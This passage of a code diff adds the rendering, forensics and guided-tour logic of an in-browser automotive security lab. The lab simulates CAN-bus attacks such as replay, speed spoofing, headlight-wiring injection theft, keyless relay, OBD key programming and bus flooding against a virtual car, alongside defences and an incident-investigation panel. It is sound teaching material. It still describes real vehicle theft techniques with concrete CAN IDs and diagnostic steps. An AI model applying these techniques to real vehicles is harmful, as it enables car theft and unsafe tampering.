+ $("#alist").innerHTML=ATK.map(a=>{const m=S.mx[a.id];const st=m?(m.res==="success"?'<span class="pill p-bad">succeeded</span>':m.res==="blocked"?'<span class="pill p-ok">blocked</span>':m.res==="partial"?'<span class="pill p-amb">partly blocked</span>':""):"";
+  return `<button aria-pressed="${a.id===sel}" data-atk="${a.id}" id="atk-${a.id}"><span class="t">${esc(a.t)}</span><span class="sm mut">${esc(a.real)}</span>${st}</button>`;}).join("");
+ const a=ATK.find(x=>x.id===sel);const ent=a.entries.filter(e=>ENTRY[e]);
+ $("#adet").innerHTML=`<p style="margin:0">${esc(a.how)}</p><div class="row sm"><span class="mut">Tool:</span> ${esc(a.tool)}</div>
+  <div class="row">${ent.length>1?`<label class="f" style="flex:1">Entry point<select id="entry">${ent.map(e=>`<option value="${e}" ${S.ui.entry===e?"selected":""}>${ENTRY[e]}</option>`).join("")}</select></label>`:`<span class="pill p-mute">Entry: ${esc(ENTRY[a.entries[0]]||({RF:"radio (no wire)",CDN:"update server / CDN"})[a.entries[0]])}</span>`}
+  <button class="b atk" id="runAtk">Run attack</button></div>`;}
+let snapCache="";
+function renderBus(){const t=now();$("#busRate").textContent=S.rate.length+" frames/s";const teach=$("#teach").checked;
+ if(S.ui.bt==="dump"){const lines=S.ring.slice(-70).reverse().map(f=>{const who=teach?` <span class="who">${esc(f.src==="ATTACKER"?"◀ attacker via "+ENTRY[f.entry]:f.src==="MALWARE"?"◀ malware on head unit":f.src)}${f.rej?" · SecOC ✕":""}</span>`:"";
+   return `<div class="${f.src==="ATTACKER"||f.src==="MALWARE"?"atk":""}${f.rej?" rej":""}">(${ts(f.t)}) can0 ${hx(f.id)}#${hexs(f.d)}${who}</div>`;}).join("");$("#dump").innerHTML=lines;return;}
+ const base=S.cap.base,only=$("#onlyCh").checked;
+ const rows=Object.values(S.sniff).sort((a,b)=>a.id-b.id).map(s=>{const isNew=base&&!base.ids.has(s.id),cn=(DBC[s.id]&&DBC[s.id].cnt)||[],bd=base&&base.d[s.id];
+  const hz=s.ts.length>1?Math.round((s.ts.length-1)/((s.ts[s.ts.length-1]-s.ts[0])/1000)):0,stale=t-s.last>3000;
+  let ch=false;const bytes=[...s.d].map((b,i)=>{const diff=bd&&!cn.includes(i)&&i<5&&bd[i]!==b;if(diff)ch=true;return diff?`<span class="ch">${hb(b)}</span>`:hb(b);}).join(" ");
+  if(only&&!(isNew||ch))return"";
+  return `<tr class="${isNew?"new":""}"><td>${hx(s.id)}</td><td>${bytes}</td><td>${stale?"–":hz}</td><td>${s.n}</td><td>${isNew?'<span class="pill p-bad">NEW</span>':ch?'<span class="pill p-amb">CHANGED</span>':""}</td>${teach?`<td class="nm">${esc(DBC[s.id]?DBC[s.id].n:"Unknown")}</td>`:""}</tr>`;}).join("");
+ $("#sniffer").innerHTML=`<table class="sn"><thead><tr><th>ID</th><th>Data (hex)</th><th>Hz</th><th>Count</th><th></th>${teach?"<th>Meaning</th>":""}</tr></thead><tbody>${rows||`<tr><td colspan="6" class="nm" style="padding:14px">${only?"Nothing new or changed yet. Press Unlock on the key fob.":"No traffic yet."}</td></tr>`}</tbody></table>`;}
+
+/* ---------- lower panels ---------- */
+const sevPill=s=>`<span class="pill ${s==="critical"?"p-crit":s==="high"?"p-bad":"p-amb"}">${s}</span>`;
+const ATKNAME=Object.fromEntries(ATK.map(a=>[a.id,a.t]));
+function renderLower(){const lt=S.ui.lt;document.querySelectorAll("[data-lt]").forEach(b=>b.setAttribute("aria-selected",b.dataset.lt===lt));const el=$("#lowerBody");
+ if(lt==="soc"){const open=S.alerts.filter(a=>a.status==="open").length;
+  el.innerHTML=`<div class="hd"><div><h2>Vehicle SOC · alert queue</h2><p class="mut sm" style="margin:2px 0 0">Alerts from the in-vehicle IDS, sent over the telematics unit. ${S.def.ids?"Monitoring is on.":"<b style='color:var(--or)'>The IDS is off, so the SOC sees nothing.</b>"}</p></div><div class="row"><span class="pill ${open?"p-crit":"p-ok"}">${open} open</span><span class="pill p-mute">${S.alerts.length} total</span></div></div>
+  ${S.alerts.length?S.alerts.map((a,i)=>`<div class="alert ${a.sev==="critical"?"crit":""} ${a.status!=="open"?"closed":""}"><div><div class="row">${sevPill(a.sev)}<b>${esc(RULES[a.rule])}</b><span class="mono sm mut">${clk(a.t)}</span>${a.atk?`<span class="pill p-mute">Looks like: ${esc(ATKNAME[a.atk])}</span>`:""}</div><div style="margin-top:4px">${esc(a.text)}</div>${a.note?`<div class="sm" style="color:var(--cy2);margin-top:4px">${esc(a.note)}</div>`:""}</div>
+   <div class="row">${a.status==="open"?`<button class="b sm" data-soc="contain" data-i="${i}">Block restart</button><button class="b sm" data-soc="notify" data-i="${i}">Notify owner</button><button class="b sm" data-soc="hunt" data-i="${i}">Hunt fleet (simulated)</button><button class="b sm" data-soc="close" data-i="${i}">Close</button>`:`<span class="pill p-ok">${esc(a.status)}</span>`}</div></div>`).join(""):`<div class="empty">${S.def.ids?"No alerts yet. Run an attack.":"No alerts. Turn on “In-vehicle IDS + vehicle SOC” in Defences, then run an attack."}</div>`}`;}
+ else if(lt==="dfir")el.innerHTML=dfirHtml();
+ else if(lt==="mx")el.innerHTML=mxHtml();
+ else el.innerHTML=`<div class="hd"><h2>Event log</h2><span class="pill p-mute">${S.log.length}</span></div><div class="log">${S.log.map(l=>`<div><span class="w">${clk(l.t)}</span><span>${l.res==="fail"?'<span class="pill p-crit">'+esc(l.who)+"</span>":l.res==="ok"?'<span class="pill p-ok">'+esc(l.who)+"</span>":'<span class="pill p-mute">'+esc(l.who)+"</span>"}</span><span>${esc(l.msg)}</span></div>`).join("")||'<div class="mut">Nothing yet.</div>'}</div>`;}
+function mxHtml(){const D=Object.fromEntries(DEFS.map(d=>[d[0],d[1]]));
+ return `<div class="hd"><div><h2>Attack vs defence</h2><p class="mut sm" style="margin:2px 0 0">The last result of each attack and the defences that were on. Try “Run all attacks” with defences off, then all on.</p></div></div>
+ <div class="tbl"><table class="t"><thead><tr><th>Attack</th><th>Real-world case</th><th>Last result</th><th>Stopped by</th><th>Defences on at the time</th><th>What stops it</th></tr></thead><tbody>
+ ${ATK.map(a=>{const m=S.mx[a.id];return `<tr><td><b>${esc(a.t)}</b></td><td>${esc(a.real)}</td><td>${m?(m.res==="success"?'<span class="pill p-bad">succeeded</span>':m.res==="blocked"?'<span class="pill p-ok">blocked</span>':m.res==="partial"?'<span class="pill p-amb">partly blocked</span>':'<span class="pill p-mute">not run</span>'):'<span class="pill p-mute">not run</span>'}</td><td>${m&&m.by?esc(m.by):"–"}</td><td class="sm">${m?esc(Object.keys(m.def).filter(k=>m.def[k]).map(k=>D[k]).join(", ")||"none"):"–"}</td><td class="sm">${esc(a.stop.join(", "))}</td></tr>`;}).join("")}</tbody></table></div>`;}
+
+/* ---------- DFIR ---------- */
+function acquire(){const c=S.car,ev={at:now(),caseId:"VSL-"+new Date(BASE).toISOString().slice(0,10).replace(/-/g,"")+"-"+String(Math.random()*9000+1000|0),
+  dtcs:c.dtcs.slice(),keys:c.keys.slice(),fw:JSON.parse(JSON.stringify(c.fw)),gw:S.def.gw?S.gwlog.slice(-50):null,ids:S.def.ids?S.alerts.slice():null,tl:S.tl.slice(),cap:S.cap.frames.length};
+ ev.hash=shaHex(JSON.stringify(ev));ev.find=analyse(ev);S.dfir=ev;flags.dfir=true;log("DFIR","ok","Evidence acquired, case "+ev.caseId+", SHA-256 "+short(ev.hash));renderLower();}
+const OEMH={ECM:shaHex("ECM-7.4.2"),BCM:shaHex("BCM-3.1.0"),IVI:shaHex("IVI-5.2.0")};
+function analyse(ev){const F=[],T=ev.tl,near=(e,pred,ms)=>T.some(x=>pred(x)&&Math.abs(x.t-e.t)<ms);
+ T.filter(e=>e.noBcm).forEach(e=>F.push({t:e.t,title:"Doors unlocked by a CAN message the BCM never sent",body:"At "+clk(e.t)+" the door actuators unlocked, but the BCM logged no unlock and there was no key-fob event. Someone put the message on CAN (replay or injection) via the "+ENTRY[e.entry]+".",fix:"SecOC on door messages; gateway filtering for the OBD path."}));
+ const hl=T.find(e=>e.headlamp);if(hl){const im=T.find(e=>e.keyMsg&&!e.rf&&e.t>=hl.t);F.push(im?{t:hl.t,title:"CAN injection through the headlight wiring",body:"Headlamp fault codes B1A31/U0155 at "+clk(hl.t)+", then the immobiliser was released at "+clk(im.t)+" by a “key valid” message with no key-fob radio exchange. This matches the 2023 RAV4 theft pattern.",fix:"SecOC on smart-key messages; IDS rule for key messages without RF."}:{ok:true,t:hl.t,title:"Attempted CAN injection through the headlight wiring",body:"Headlamp fault codes B1A31/U0155 at "+clk(hl.t)+" show the headlight was unplugged, but the immobiliser was never released. The injection failed. Inspect the front bumper for damage.",fix:"Defence worked (SecOC). Report the attempt to the owner and insurer."});}
+ if(ev.keys.length>2){const k=ev.keys[2];F.push({t:T.find(e=>e.newKey)?.t||ev.at,title:"Unknown key programmed in slot 3",body:"Added at "+k.added+" by "+k.via+". The owner has two keys. Disable slot 3 and check the car for hidden OBD devices.",fix:"Strong diagnostic access (HSM seed-key with lockout); IDS alert on off-site diagnostic sessions."});}
+ T.filter(e=>e.udsFail).forEach(e=>F.push({ok:true,t:e.t,title:"Failed key-programming attempt",body:"At "+clk(e.t)+" an OBD tester failed security access 3 times and was locked out. Attempted theft; no key was added.",fix:"Defence worked. Keep the lockout and alerting."}));
+ const fwBad=Object.entries(ev.fw).filter(([e,f])=>f.h!==OEMH[e]&&f.bad);fwBad.forEach(([e,f])=>{const o=T.find(x=>x.ota);F.push({t:o?o.t:ev.at,title:"Head-unit firmware matches no OEM release",body:e+" "+f.v+" hash "+short(f.h)+" is not in the OEM manifest list. Installed "+(o?"at "+clk(o.t)+" ":"")+"through the normal update path, so check the CDN and update-server logs for tampering.",fix:"Signed OTA + secure boot; firmware attestation to the SOC."});});
+ T.filter(e=>e.otaRej).forEach(e=>F.push({ok:true,t:e.t,title:"Tampered update rejected",body:"At "+clk(e.t)+" the head unit rejected an update whose manifest signature was invalid. The update server or CDN is compromised: start an incident there.",fix:"Defence worked. Rotate the CDN credentials and check other cars."}));
+ const br=T.filter(e=>e.brakeOff);if(br.length)F.push({t:br[0].t,title:"Chassis command from the infotainment domain",body:"Brake assist was disabled at "+clk(br[0].t)+" by CAN ID 0x1A0 coming from the "+ENTRY[br[0].entry]+". The head unit should never send chassis commands: remote compromise path (Jeep 2015 pattern).",fix:"Gateway filtering between domains; SecOC on chassis messages."});
+ const pe=T.filter(e=>e.fob==="passive");pe.forEach(e=>{if(near(e,x=>x.start,15000))F.push({t:e.t,title:"Genuine key authentication followed by a start, at night",body:"At "+clk(e.t)+" the car saw a valid passive-entry exchange, then a start. Vehicle data alone can't prove a relay attack. Check CCTV and where the fob was, and look for UWB data (not fitted on this car).",fix:"UWB distance bounding; motion-sleep key fobs."});});
+ T.filter(e=>e.uwb).forEach(e=>F.push({ok:true,t:e.t,title:"Relay attempt refused",body:"At "+clk(e.t)+" UWB measured the key about 31 m away and refused entry.",fix:"Defence worked."}));
+ const fl=S.cap.frames.filter(f=>f.id===0x244&&f.src==="ATTACKER"&&f.d[3]===0x5D);if(fl.length)F.push({t:fl[0].t,title:"Speed message flooded in your capture",body:fl.length+" extra frames on ID 0x244 at "+clk(fl[0].t)+", far above the normal 10 per second: speedometer spoofing.",fix:"SecOC on speed messages; IDS frequency rule."});
+ T.filter(e=>e.dos).forEach(e=>F.push({t:e.t,title:"CAN bus flooded with ID 000",body:"At "+clk(e.t)+" the bus was flooded from the "+ENTRY[e.entry]+", so ECUs couldn't transmit (fault code U0001). CAN has no built-in defence against this: it must be detected and the source isolated.",fix:"Gateway filtering on the OBD path; IDS flood rule; bus guardians in newer designs."}));
+ const fz=T.find(e=>e.fuzz);if(fz)F.push({t:fz.t,title:"Unexpected messages on the bus (fuzzing or a faulty device)",body:"At "+clk(fz.t)+" the indicators changed on an ID 188 frame the BCM never sent. Random-looking frames point to fuzzing, or a faulty aftermarket device on the "+ENTRY[fz.entry]+".",fix:"SecOC on more IDs; IDS unknown-ID and rate rules."});
+ const sx=S.cap.frames.filter(f=>f.id===0x244&&f.src==="ATTACKER"&&f.d[3]===0&&f.d[4]===0);if(sx.length>5)F.push({t:sx[0].t,title:"Speed frames interleaved with the real ones",body:sx.length+" extra ID 244 frames at "+clk(sx[0].t)+", each a few ms after a real frame, at a normal-looking rate. A rate rule misses this; timing analysis catches it.",fix:"SecOC on speed messages; IDS timing rule."});
+ return F.sort((a,b)=>a.t-b.t);}
+function dfirHtml(){const d=S.dfir;
+ const st=`<div class="steps">${[["1 · Preserve","Don't start the car. Hash the evidence. Chain of custody."],["2 · Acquire","Fault codes (UDS 0x19), key list, firmware hashes (0x22), gateway and IDS logs."],["3 · Analyse","Look for events that don't fit: unlocks with no key, unknown keys, bad hashes."],["4 · Timeline","Put every event in order."],["5 · Report","Root cause and fixes."]].map(([a,b])=>`<div class="st"><b>${a}</b><span class="sm mut">${b}</span></div>`).join("")}</div>`;
+ if(!d)return `<div class="hd"><div><h2>DFIR · investigate the car</h2><p class="mut sm" style="margin:2px 0 0">Run one or more attacks, then acquire the evidence as an investigator would.</p></div><button class="b pri" id="acq">Acquire evidence</button></div>${st}`;
+ const okH=(e,f)=>f.h===OEMH[e];
+ return `<div class="hd"><div><h2>DFIR · case ${esc(d.caseId)}</h2><p class="mut sm mono" style="margin:2px 0 0">Acquired ${clk(d.at)} · evidence SHA-256 ${esc(d.hash)}</p></div><div class="row"><button class="b" id="acq">Re-acquire</button><button class="b" id="copyRep">Copy report</button><button class="b" id="copyCap">Copy candump log</button><button class="b" id="dlRep">Download report</button><span class="sm mut" id="copyRes"></span></div></div>${st}
+ <h2 style="margin-top:6px">Findings</h2>${d.find.length?d.find.map(f=>`<div class="find ${f.ok?"ok":""}"><b>${esc(f.title)}</b><p>${esc(f.body)}</p><p style="color:var(--cy2)">Prevent: ${esc(f.fix)}</p></div>`).join(""):'<div class="empty">No signs of attack in the evidence.</div>'}
+ <div class="grid" style="grid-template-columns:repeat(auto-fit,minmax(280px,1fr))">
+  <div><h3>Fault codes · UDS 0x19 ReadDTCInformation</h3><div class="tbl"><table class="t"><thead><tr><th>Code</th><th>Meaning</th><th>Stored</th></tr></thead><tbody>${d.dtcs.map(x=>`<tr><td class="mono">${x.code}</td><td>${esc(x.txt)}</td><td class="mono">${clk(x.t)}</td></tr>`).join("")||'<tr><td colspan="3" class="mut">No fault codes</td></tr>'}</tbody></table></div></div>
+  <div><h3>Programmed keys · immobiliser</h3><div class="tbl"><table class="t"><thead><tr><th>Slot</th><th>Key</th><th>Added</th></tr></thead><tbody>${d.keys.map(k=>`<tr><td>${k.slot}</td><td>${k.slot>2?'<span class="pill p-crit">'+esc(k.label)+"</span>":esc(k.label)}</td><td class="sm">${esc(k.added)} · ${esc(k.via)}</td></tr>`).join("")}</tbody></table></div></div>
+  <div><h3>Firmware integrity · UDS 0x22 vs OEM list</h3><div class="tbl"><table class="t"><thead><tr><th>ECU</th><th>Version</th><th>Hash</th><th></th></tr></thead><tbody>${Object.entries(d.fw).map(([e,f])=>`<tr><td>${e}</td><td class="mono">${f.v}</td><td class="mono sm">${short(f.h)}</td><td>${okH(e,f)?'<span class="pill p-ok">matches</span>':'<span class="pill p-crit">unknown</span>'}</td></tr>`).join("")}</tbody></table></div></div>
+  <div><h3>Other sources</h3><div class="tbl"><table class="t"><tbody><tr><td>Gateway log</td><td>${d.gw?d.gw.length+" blocked messages":'<span style="color:var(--or)">Not available (gateway filtering off)</span>'}</td></tr><tr><td>IDS / SOC alerts</td><td>${d.ids?d.ids.length+" alerts":'<span style="color:var(--or)">Not available (IDS off)</span>'}</td></tr><tr><td>Your CAN capture</td><td>${d.cap} frames</td></tr></tbody></table></div></div>
+ </div>
+ <h3>Timeline · vehicle event recorder</h3><div class="tbl"><table class="t"><thead><tr><th>Time</th><th>Event</th><th>Detail</th></tr></thead><tbody>${d.tl.map(e=>`<tr><td class="mono">${clk(e.t)}</td><td>${esc(e.ev)}</td><td class="sm">${esc(e.detail)}</td></tr>`).join("")||'<tr><td colspan="3" class="mut">No events</td></tr>'}</tbody></table></div>`;}
+function reportText(){const d=S.dfir;const L=[];L.push("VEHICLE SECURITY INCIDENT REPORT","Case "+d.caseId+" · acquired "+clk(d.at)+" (vehicle time)","Evidence SHA-256: "+d.hash,"");
+ L.push("FINDINGS");d.find.forEach((f,i)=>L.push((i+1)+". "+f.title,"   "+f.body,"   Prevent: "+f.fix));if(!d.find.length)L.push("None.");
+ L.push("","FAULT CODES");d.dtcs.forEach(x=>L.push(x.code+"  "+x.txt+"  "+clk(x.t)));L.push("","KEYS");d.keys.forEach(k=>L.push("Slot "+k.slot+": "+k.label+" · "+k.added+" · "+k.via));
+ L.push("","FIRMWARE");Object.entries(d.fw).forEach(([e,f])=>L.push(e+" "+f.v+" "+f.h+(f.h===OEMH[e]?"  OK":"  UNKNOWN")));
+ L.push("","TIMELINE");d.tl.forEach(e=>L.push(clk(e.t)+"  "+e.ev+" — "+e.detail));return L.join("\n");}
+let DL;async function getDL(){if(DL!==undefined)return DL;try{DL=(window.claude&&window.claude.use)?await window.claude.use("downloads"):null;}catch(e){DL=null;}return DL;}
+async function download(name,text){if(!text){log("Lab","warn","Nothing to download yet.");return;}const dl=await getDL();
+ if(dl){const n=name.replace(/\.log$/,"-candump.txt");try{await dl.save({filename:n,data:text});log("Lab","ok","Saved "+n+" (candump format; rename to .log for SavvyCAN or canplayer if needed).");}catch(e){log("Lab","warn","Download "+(e&&e.code==="declined"?"declined":"not available in this view")+". Use Copy instead.");}return;}
+ try{const u=URL.createObjectURL(new Blob([text],{type:"text/plain"}));const a=document.createElement("a");a.href=u;a.download=name;document.body.appendChild(a);a.click();a.remove();setTimeout(()=>URL.revokeObjectURL(u),3000);log("Lab","info","Download started: "+name+". If nothing arrives, this viewer blocks downloads: use the offline copy or Copy.");}catch(e){log("Lab","warn","Download blocked here. Use Copy instead.");}}
+const candump=()=>S.cap.frames.map(f=>`(${ts(f.t)}) can0 ${hx(f.id)}#${hexs(f.d)}`).join("\n")+(S.cap.frames.length?"\n":"");
+async function copy(txt){try{await navigator.clipboard.writeText(txt);$("#copyRes").textContent="Copied.";}catch(e){$("#copyRes").textContent="Copy blocked in this view.";}}
+
+/* ---------- guided tour ---------- */
+const TOUR=[
+ {t:"Meet the car",d:"A connected car with a CAN bus. Every defence is off, like many older cars. Watch the car, the bus and the attacker console.",f:"#carCard",ok:()=>true},
+ {t:"Start sniffing the CAN bus",d:"Click “Start capture”. This is candump on an adapter plugged into the OBD-II port.",f:"#capBtn",ok:()=>S.cap.on},
+ {t:"Mark a baseline",d:"Click “Mark baseline”, then tick “Only new or changed”. Everything that happens next will stand out.",f:"#baseBtn",ok:()=>!!S.cap.base},
+ {t:"Unlock the car with the key fob",d:"Press “Unlock (key fob)”. Watch the sniffer: ID 19B appears as NEW. That's the door-unlock message.",f:"#fobUnlock",ok:()=>flags.ownerUnlocked},
+ {t:"Replay the unlock",d:"Choose “Replay the unlock” and click Run attack. The console locks the car first, then sends the recorded bytes.",f:"#atk-replay",ok:()=>flags.replayOk},
+ {t:"Spoof the speedometer",d:"Choose “Spoof the speedometer” and run it. The gauge jumps to 240 km/h while the car is parked.",f:"#atk-spoof",ok:()=>flags.spoofOk},
+ {t:"Steal the car: CAN injection",d:"Choose “CAN injection theft” and run it. Fake “key valid” messages through the headlight wiring start the engine.",f:"#atk-theft",ok:()=>flags.theftOk},
+ {t:"Defend: turn on SecOC",d:"Switch on “SecOC message authentication”. Messages now carry a freshness counter and a MAC.",f:"#def-secoc",ok:()=>S.def.secoc},
+ {t:"Replay again",d:"Run “Replay the unlock” again. The old recording has no valid MAC, so the doors stay locked.",f:"#atk-replay",ok:()=>flags.replayBlocked},
+ {t:"Add a SOC: turn on the IDS, turn off SecOC",d:"Switch on “In-vehicle IDS + vehicle SOC” and switch SecOC off, then run the theft again. Alerts appear below.",f:"#def-ids",ok:()=>S.def.ids&&S.alerts.length>0},
+ {t:"Respond as the SOC",d:"In the Vehicle SOC panel, click “Block restart” on the critical alert. The thief can't restart the car.",f:"#lower",ok:()=>S.car.contained},
+ {t:"Investigate as DFIR",d:"Open the DFIR tab and click “Acquire evidence”. Read the findings, the fault codes and the timeline.",f:"#dfirTab",ok:()=>!!S.dfir},
+ {t:"Compare everything",d:"Open “Attack vs defence”. Try “All on” and “Run all attacks”. Click Next for Part 2 (five more attacks), or switch to Free play.",f:"#lower",ok:()=>true},
+ {t:"Part 2 · Keyless relay",d:"Click “All off”, then “Demo reset”. Choose “Keyless relay attack” and run it. The key is 30 m away in the house, yet the car opens and starts.",f:"#atk-relay",ok:()=>flags.relay_success},
+ {t:"Stop the relay with UWB",d:"Switch on “UWB distance bounding” and run the relay again. The key is measured at about 31 m and refused. SecOC and the IDS can't see this attack; only UWB stops it.",f:"#def-uwb",ok:()=>flags.relay_blocked},
+ {t:"OBD key programming",d:"Click “All off”, then “Demo reset”. Run “OBD key programming” and read the UDS bytes: session, seed, key, program key. Then switch on “Strong diagnostic access” and run it again.",f:"#atk-uds",ok:()=>flags.uds_success&&flags.uds_blocked},
+ {t:"Stealth spoof vs the timing rule",d:"Switch on the IDS only. Run “Stealth speed spoof”: the gauge shows 0 while the car drives at 40. In the SOC tab, the timing rule fires but the flood rule doesn't.",f:"#atk-stealth",ok:()=>flags.stealth_success&&S.alerts.some(a=>/Timing/.test(a.text))},
+ {t:"Bus flood",d:"Run “Bus flood (denial of service)”. The CAN bus lamp shows FLOODED and every reading freezes. Even SecOC can't stop a flood; only blocking the entry point helps.",f:"#atk-dos",ok:()=>flags.dos_success||flags.dos_blocked},
+ {t:"You're done",d:"You've run every attack type. Use Free play to mix defences, or open DFIR and write your own incident report.",f:"#lower",ok:()=>true}];
+let tour=0,guided=true;
+function renderTour(){$("#tour").classList.toggle("on",guided);document.querySelectorAll(".glow").forEach(e=>e.classList.remove("glow"));if(!guided)return;
+ const s=TOUR[tour];$("#tN").textContent=(tour+1)+"/"+TOUR.length;$("#tT").textContent=s.t;$("#tD").textContent=s.d;$("#tDone").textContent=s.ok()?"✓ Done. Click Next.":"";
+ const f=$(s.f);if(f)f.classList.add("glow");$("#tBack").disabled=tour===0;$("#tNext").textContent=tour===TOUR.length-1?"Finish":"Next";}
+
+/* ---------- events ---------- */
+document.addEventListener("click",async e=>{const b=e.target.closest("button");if(!b||b.disabled)return;
+ if(b.dataset.def){const k=b.dataset.def;S.def[k]=!S.def[k];if(k==="secoc"){for(const x of Object.keys(fv))delete fv[x];for(const x of Object.keys(rv))delete rv[x];}
+  log("Defence",S.def[k]?"ok":"info",DEFS.find(d=>d[0]===k)[1]+(S.def[k]?" on":" off"));render();renderLower();renderTour();return;}
+ if(b.dataset.atk){S.ui.atk=b.dataset.atk;S.ui.entry=null;renderAtk();renderTour();return;}
+ if(b.dataset.bt){S.ui.bt=b.dataset.bt;document.querySelectorAll("[data-bt]").forEach(x=>x.setAttribute("aria-selected",x===b));$("#snPane").hidden=S.ui.bt!=="sniff";$("#dumpPane").hidden=S.ui.bt!=="dump";renderBus();return;}
+ if(b.dataset.lt){S.ui.lt=b.dataset.lt;renderLower();renderTour();return;}
+ if(b.dataset.soc){const a=S.alerts[+b.dataset.i],k=b.dataset.soc;
+  if(k==="contain"){S.car.contained=true;if(S.car.engine&&S.car.speed<2){S.car.engine=false;S.car.immob=true;}a.note="Restart blocked remotely at "+clk()+". The car can't be started again until the owner proves identity.";tl("Remote immobilisation","Sent by the vehicle SOC",{contained:true});log("SOC","ok","Restart blocked remotely.");}
+  if(k==="notify"){a.note="Owner notified by app push and SMS at "+clk()+".";log("SOC","ok","Owner notified.");}
+  if(k==="hunt"){const n=Math.random()*4|0;a.note="Fleet hunt: SIMULATED RESULT, not real data. "+(n?n+" other car(s) of this model show the same pattern tonight.":"No other car shows this pattern.");log("SOC","info",a.note);}
+  if(k==="close"){a.status="closed";}render();renderLower();return;}
+ const id=b.id;
+ if(id==="fobUnlock")fobBtn(true);if(id==="fobLock")fobBtn(false);if(id==="engBtn")engine("owner");
+ if(id==="leftBtn"){S.car.left=!S.car.left;S.car.right=false;}if(id==="rightBtn"){S.car.right=!S.car.right;S.car.left=false;}if(id==="hazBtn")S.car.haz=!S.car.haz;
+ if(id==="capBtn"){S.cap.on=!S.cap.on;if(S.cap.on){S.cap.frames=[];S.cap.base=null;log("Attacker","info","candump started on the OBD-II port.");}render();}
+ if(id==="baseBtn"){S.cap.base={t:now(),ids:new Set(Object.keys(S.sniff).map(Number)),d:Object.fromEntries(Object.values(S.sniff).map(s=>[s.id,s.d]))};$("#onlyCh").checked=true;log("Attacker","info","Baseline marked.");render();}
+ if(id==="runAtk"){S.ui.entry=$("#entry")?$("#entry").value:null;await runAtk(S.ui.atk);}
+ if(id==="runAll"){for(const a of ATK){if(a.id==="replay"&&!capturedUnlock()){S.cap.on=true;S.cap.base=S.cap.base||null;fobBtn(true);await sleep(300);}resetCarKeep();S.ui.atk=a.id;renderAtk();await runAtk(a.id);await sleep(700);}S.ui.lt="mx";renderLower();}
+ if(id==="allOn"||id==="allOff"){for(const k of Object.keys(S.def))S.def[k]=id==="allOn";for(const x of Object.keys(fv))delete fv[x];for(const x of Object.keys(rv))delete rv[x];render();renderLower();}
+ if(id==="acq")acquire();if(id==="copyRep"&&S.dfir)copy(reportText());
+ if(id==="copyCap")copy(candump()||"# capture is empty");
+ if(id==="dlLog")download("vehicle-lab-"+clk().replace(/:/g,"")+".log",candump());
+ if(id==="dlRep"&&S.dfir)download("incident-"+S.dfir.caseId+".txt",reportText());
+ if(id==="presBtn"){const on=!document.body.classList.contains("pres");document.body.classList.toggle("pres",on);b.setAttribute("aria-pressed",on);}
+ if(id==="zIn"||id==="zOut"){const z=Math.min(1.6,Math.max(.7,(+getComputedStyle(document.documentElement).getPropertyValue("--z")||1)+(id==="zIn"?.1:-.1)));document.documentElement.style.setProperty("--z",z.toFixed(2));}
+ if(id==="demoReset"){const keep={def:{...S.def},cap:S.cap,mx:S.mx,log:S.log,sniff:S.sniff};resetCar(false);Object.assign(S,keep);for(const k of Object.keys(alertAt))delete alertAt[k];for(const k of [idsWin,idsLast,idsTim])for(const x of Object.keys(k))delete k[x];$("#term").innerHTML="";$("#verdict").innerHTML="";log("Lab","info","Demo reset: fresh car, alerts and evidence cleared; capture and defences kept.");renderLower();}
+ if(id==="resetAll"){resetCar(false);for(const k of Object.keys(alertAt))delete alertAt[k];for(const k of [idsWin,idsLast,idsTim])for(const x of Object.keys(k))delete k[x];S.alerts=[];S.mx={};S.dfir=null;for(const k of Object.keys(flags))delete flags[k];for(const k of Object.keys(S.sniff))delete S.sniff[k];tour=0;$("#term").innerHTML="";$("#verdict").innerHTML="";log("Lab","info","Lab reset.");render();renderLower();}
+ if(id==="mGuided"||id==="mFree"){guided=id==="mGuided";$("#mGuided").setAttribute("aria-pressed",guided);$("#mFree").setAttribute("aria-pressed",!guided);}
+ if(id==="tNext"){if(tour<TOUR.length-1)tour++;else{guided=false;$("#mGuided").setAttribute("aria-pressed",false);$("#mFree").setAttribute("aria-pressed",true);}}
+ if(id==="tBack"&&tour>0)tour--;
+ if(["tNext","tBack"].includes(id)){const s=TOUR[tour];if(s.f==="#lower"&&tour===12){S.ui.lt="mx";renderLower();}if(s.f==="#lower"&&tour===TOUR.length-1){S.ui.lt="dfir";renderLower();}if(s.f==="#lower"&&tour===10){S.ui.lt="soc";renderLower();}const f=$(s.f);if(f&&guided)f.scrollIntoView({behavior:"smooth",block:"center"});}
+ render();renderTour();});
+function resetCarKeep(){const sn=S.sniff;resetCar(true);S.sniff=sn;}
+$("#spd").addEventListener("input",e=>{S.car.target=+e.target.value;if(!S.car.engine&&+e.target.value>0)log("Owner","warn","Start the engine first.");render();});
+$("#fobLoc").addEventListener("change",e=>{S.fob=e.target.value;render();});
+document.addEventListener("change",e=>{if(e.target.id==="entry")S.ui.entry=e.target.value;if(e.target.id==="teach"||e.target.id==="onlyCh")renderBus();});
+
+/* ---------- loops ---------- */
+let frame=0;
+function loop(){tick();frame++;if(frame%3===0){$("#clock").textContent=clk();renderBus();$("#gauge").innerHTML=gaugeSvg(S.car.disp);$("#lamps").innerHTML=lampsHtml();}
+ if(frame%8===0){$("#carFig").innerHTML=carSvg();if(guided)$("#tDone").textContent=TOUR[tour].ok()?"✓ Done. Click Next.":"";if(S.cap.on)$("#capInfo").textContent=`Capturing: ${S.cap.frames.length} frames${S.cap.base?" · baseline marked at "+clk(S.cap.base.t):""}.`;}}
+initOEM().then(()=>{log("Lab","info","Lab ready. OEM signing key generated (ECDSA P-256, non-extractable).");render();renderLower();renderTour();setInterval(loop,50);})
+ .catch(err=>{document.querySelector(".wrap").insertAdjacentHTML("afterbegin",`<div class="card"><h2>The lab could not start</h2><p>${esc(err.message)}. Use a current Chrome, Edge or Firefox.</p></div>`);});
+}
+</script>
+</body>
+</html>
